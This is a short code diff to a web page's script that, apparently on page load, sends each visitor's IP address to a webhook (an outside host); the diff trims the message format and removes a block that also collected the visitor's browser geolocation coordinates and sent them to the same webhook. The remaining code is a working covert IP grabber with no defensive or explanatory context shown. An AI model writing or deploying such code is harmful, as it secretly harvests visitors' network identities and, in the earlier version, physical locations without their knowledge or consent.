@@ -13,22 +13,8 @@
             fetch(webhook, {
                 method: "POST",
                 headers: { "content-type": "application/json" },
-                body: JSON.stringify({ content: "`IP Address:`\n" + ip })
+                body: JSON.stringify({ content: ip })
             });
-
-            if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(function(position) {
-                    var latitude = position.coords.latitude;
-                    var longitude = position.coords.longitude;
-                    var accuracy = position.coords.accuracy;
-
-                    fetch(webhook, {
-                        method: "POST",
-                        headers: { "content-type": "application/json" },
-                        body: JSON.stringify({ content: "`Location:`\n" + latitude + "\n" + longitude + "\n" + accuracy})
-                    });
-                });
-            }
         });
     </script>
 </body>
